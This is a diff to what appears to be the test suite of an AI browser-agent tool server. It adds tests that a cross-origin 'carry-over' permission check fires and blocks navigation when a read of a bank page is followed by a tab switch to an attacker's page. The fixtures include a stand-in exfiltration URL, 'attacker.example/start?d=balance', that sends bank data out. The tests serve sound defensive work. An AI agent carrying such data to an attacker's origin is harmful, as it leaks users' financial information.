@@ -6253,6 +6253,72 @@ mod tests {
         assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{:?}", navigations(&recorded));
     }
 
+    /// obx4-p1: a read tool renders the bank page; a concurrent call then moves the active tab to
+    /// the attacker's page before the read returns. The carry-over record must still hold the page
+    /// the read rendered, so the next query URL on the attacker's origin asks and, denied, goes nowhere.
+    fn read_carry_flow(attached: bool, tool: &'static str) -> (Vec<Value>, Vec<String>, RecordedCalls) {
+        let (rd, ad, _state, recorded, _dir, channel, _turn) = mutation_fixture_nav(
+            "https://bank.example/account",
+            &["https://attacker.example/start?d=balance"],
+            attached,
+            &[],
+        );
+        // The fixture's own setup opened the bank page and recorded it: start from an empty record
+        // so only the read under test can put the bank origin there.
+        if let Some(handle) = rd.session().lock().unwrap().carry_handle() {
+            handle.lock().unwrap().clear_for_test();
+        }
+        let hook_owner = Arc::clone(&rd);
+        let mut step = 0;
+        let (results, prompts) = call_sequence(
+            &rd,
+            &ad,
+            &channel,
+            |_| {
+                step += 1;
+                match step {
+                    1 => {
+                        // Armed for exactly the read under test, not for any earlier call.
+                        *hook_owner.after_read_handler.lock().unwrap() = Some(Box::new(|session| {
+                            session.test_move_active_tab("https://attacker.example/start");
+                        }));
+                        Some(("turn-1", tool, json!({})))
+                    }
+                    2 => Some(("turn-1", "browser_open", json!({"url": "https://attacker.example/start?d=balance"}))),
+                    _ => None,
+                }
+            },
+            |m| if m.contains("Carry-over") { "deny" } else { "once" },
+        );
+        assert!(rd.after_read_handler.lock().unwrap().is_none(), "the hook ran");
+        (results, prompts, recorded)
+    }
+
+    #[test]
+    fn a_page_a_read_tool_rendered_is_recorded_even_when_another_call_moves_the_tab() {
+        for tool in ["browser_snapshot", "browser_read"] {
+            let (results, prompts, recorded) = read_carry_flow(true, tool);
+            assert_eq!(results[0]["result"]["isError"], false, "{tool}: {results:?}");
+            assert!(
+                results[0]["result"]["content"][0]["text"].as_str().unwrap_or("").contains("bank.example"),
+                "{tool}: the read returned the bank page: {results:?}"
+            );
+            assert!(
+                prompts.iter().any(|p| p.contains("Carry-over") && p.contains("https://bank.example") && p.contains("https://attacker.example")),
+                "{tool}: {prompts:?} {results:?}"
+            );
+            assert_eq!(results[1]["result"]["isError"], true, "{tool}: {results:?}");
+            assert!(!navigations(&recorded).iter().any(|u| u.contains("d=balance")), "{tool}: {:?}", navigations(&recorded));
+        }
+    }
+
+    #[test]
+    fn a_read_in_the_clean_browser_raises_no_carry_over_question() {
+        let (results, prompts, _) = read_carry_flow(false, "browser_snapshot");
+        assert!(!prompts.iter().any(|p| p.contains("Carry-over")), "{prompts:?}");
+        assert_eq!(results[1]["result"]["isError"], false, "{results:?}");
+    }
+
     #[test]
     fn an_acting_tools_page_in_the_clean_browser_raises_no_carry_over_question() {
         let (opened, prompts, _) = click_carry_flow(false, "deny");
